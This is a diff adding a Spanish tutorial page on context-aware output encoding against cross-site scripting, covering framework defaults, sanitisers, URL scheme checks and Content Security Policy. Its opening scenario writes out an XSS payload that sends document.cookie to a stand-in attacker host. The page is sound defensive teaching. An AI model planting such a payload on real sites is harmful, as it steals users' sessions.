@@ -1,0 +1,106 @@
+---
+sidebar_custom_props:
+  quality_attribute: seguridad
+  design_kind: tecnica
+slug: /diseno-arquitectura/tecnicas/seguridad/codificacion-salida
+title: "Codificación de salida según el contexto"
+description: "Codificar los datos al insertarlos en HTML, atributos, JavaScript o URLs, para que el navegador los trate como texto y no como código."
+sidebar_position: 4
+learning_id: design-tecnicas-seguridad-codificacion-salida
+learning_type: técnica
+---
+
+import {briefBank} from './codificacion-salida-questions';
+import {codificacionSalidaExample} from '@site/src/data/examples/transversales';
+
+<ContentMeta area="Diseño y arquitectura" level="básico" type="técnica" />
+
+<KnowledgeBlock kind="summary" title="Codificación de salida según el contexto en 30 segundos">
+
+- El **XSS** ocurre cuando datos del usuario se insertan en una página y el navegador los ejecuta como código.
+- La defensa es **codificar al mostrar**, según el **contexto**: HTML, atributo, URL, JavaScript, CSS.
+- Los frameworks modernos codifican por defecto; los riesgos están en las vías de escape (`innerHTML`, `dangerouslySetInnerHTML`, `th:utext`).
+
+</KnowledgeBlock>
+
+## El problema
+
+En el foro de un curso, un estudiante publica un comentario con `<img src=x onerror="fetch('https://atacante.ej/?c='+document.cookie)">`. La página muestra los comentarios con `innerHTML`. Cada estudiante y docente que abre el hilo envía su sesión al atacante.
+
+## La idea
+
+<KnowledgeBlock kind="concept" title="Codificación de salida según el contexto">
+La **codificación de salida** transforma los caracteres especiales de un contexto en su representación segura: en HTML, `<` se convierte en `&lt;`. Así el navegador muestra el texto en lugar de interpretarlo. La codificación depende del **contexto**, porque cada uno (cuerpo HTML, atributo, URL, cadena JavaScript) tiene caracteres especiales distintos.
+</KnowledgeBlock>
+
+```mermaid
+flowchart LR
+  D["Dato: #lt;img onerror=…#gt;"] --> C{Contexto}
+  C -- "cuerpo HTML" --> H["#amp;lt;img onerror=…#amp;gt;<br/>(se muestra como texto)"]
+  C -- "atributo" --> A["codificar comillas y ampersand"]
+  C -- "URL" --> U["encodeURIComponent"]
+  C -- "JavaScript" --> J["JSON serializado, no concatenado"]
+```
+
+Reglas:
+
+- **Codificar al mostrar, no al guardar.** El mismo dato puede mostrarse en HTML, en un correo y en un CSV; cada salida tiene su codificación.
+- **Usar la codificación del framework.** React, Angular, Vue, Thymeleaf (`th:text`) y la mayoría de motores codifican por defecto. Las vulnerabilidades aparecen al usar las salidas sin codificar.
+- **Si hace falta HTML del usuario** (texto enriquecido en el foro), **sanearlo** con una librería mantenida (DOMPurify, OWASP Java HTML Sanitizer) y una lista de etiquetas permitidas, nunca con expresiones regulares.
+- **URLs del usuario**: comprobar que el esquema sea `https:` antes de ponerlas en un `href` (un `javascript:` ejecuta código).
+- **Defensa en profundidad**: una **Content Security Policy** que prohíba scripts en línea limita el daño si una codificación falla, y las cookies de sesión con `HttpOnly` no son legibles desde JavaScript.
+
+
+
+## En código
+
+
+
+<CodeLanguages
+  title="Mostrar texto del usuario de forma segura"
+  java={codificacionSalidaExample.java}
+  typescript={codificacionSalidaExample.typescript}
+/>
+
+El comentario malicioso del ejemplo, mostrado con `{c.texto}`, aparece en pantalla como texto literal: los estudiantes ven el código, pero el navegador no lo ejecuta.
+
+## Cuándo usarlo y cuándo no
+
+| Úsalo cuando… | Evítalo cuando… |
+|---|---|
+| Siempre que muestres datos que no escribiste tú. | — |
+| Al generar HTML, correos, URLs o JavaScript con datos. | — |
+| Al permitir texto enriquecido. | Nunca sin saneado. |
+
+## Errores comunes
+
+- **Codificar al guardar** y luego mostrar en otro contexto.
+- **Usar `innerHTML`** o equivalentes con datos del usuario.
+- **Sanear con expresiones regulares.**
+- **Ignorar el esquema** de las URLs (`javascript:`).
+- **Sin CSP**, confiando en una sola capa.
+
+## Qué ganas y qué pagas
+
+<KnowledgeBlock kind="decision" title="Compromisos de Codificación de salida según el contexto">
+Ganamos **protección contra XSS**, uno de los riesgos más frecuentes. Pagamos con disciplina para no usar vías de escape y, si se permite HTML, con una librería de saneado y su configuración.
+</KnowledgeBlock>
+
+## Relaciones {#atributos-relacionados}
+
+- **Equivalente para SQL:** [consultas parametrizadas](/theory/diseno-arquitectura/tecnicas/seguridad/consultas-parametrizadas/).
+- **Complementa a:** [validación en límites](/theory/diseno-arquitectura/tecnicas/seguridad/validacion-en-limites/).
+- **Protege las:** [sesiones](/theory/diseno-arquitectura/tecnicas/seguridad/gestion-sesiones/).
+- **Principio:** [defensa en profundidad](/theory/diseno-arquitectura/principios/seguridad/defensa-profundidad/).
+
+## Practica
+
+<div id="practica-y-quizzes">
+  <QuizWorkbench bank={briefBank} />
+</div>
+
+## Fuentes
+
+- [OWASP — Cross Site Scripting Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html).
+- [MDN — Content Security Policy](https://developer.mozilla.org/es/docs/Web/HTTP/CSP).
+- [DOMPurify](https://github.com/cure53/DOMPurify).
